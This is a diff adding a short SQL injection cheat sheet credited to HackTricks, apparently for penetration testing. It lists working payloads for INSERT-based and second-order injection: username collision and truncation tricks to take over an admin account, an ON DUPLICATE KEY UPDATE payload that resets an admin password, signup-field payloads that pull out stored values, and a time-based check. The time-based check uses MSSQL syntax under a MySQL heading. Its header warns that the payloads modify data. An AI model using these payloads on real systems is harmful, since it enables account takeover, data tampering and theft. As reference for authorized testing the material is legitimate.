@@ -1,0 +1,20 @@
+# INSERT / second-order / data-modify SQLi. Source: HackTricks. DESTRUCTIVE — get explicit go-ahead;
+# these modify data. Prefer read-only proof where possible.
+
+## Overwrite the "master object" (e.g. admin) by creating a colliding name
+# create user:  AdMIn   (case tricks)          |   admin=
+# SQL Truncation (username length limit N): create  "admin" + (spaces to N) + "a"  -> DB trims to "admin"
+#   (NOTE: fails on modern MySQL — over-length insert errors out.)
+
+## ON DUPLICATE KEY UPDATE (change an existing admin's password)
+INSERT INTO users (email, password) VALUES ("decoy@example.com","<newhash>"),("admin@example.com","<newhash>") ON DUPLICATE KEY UPDATE password="<newhash>"-- ";
+
+## Create 2 accounts at once via a signup that stores your input (exfil a value)
+username=TEST&password=TEST&email=TEST'),('otherUsername','otherPassword',(select flag from flag limit 1))-- -
+
+## Extract with ONE account, no comment needed — hex/dec of a value
+'+(select conv(hex(substr(table_name,1,6)),16,10) FROM information_schema.tables WHERE table_schema=database() ORDER BY table_name ASC limit 0,1)+'
+# decode:  __import__('binascii').unhexlify(hex(<number>)[2:])
+
+## MySQL INSERT time-based check (add ',''' as needed to exit the VALUES list)
+name=','');WAITFOR%20DELAY%20'0:0:5'--%20-
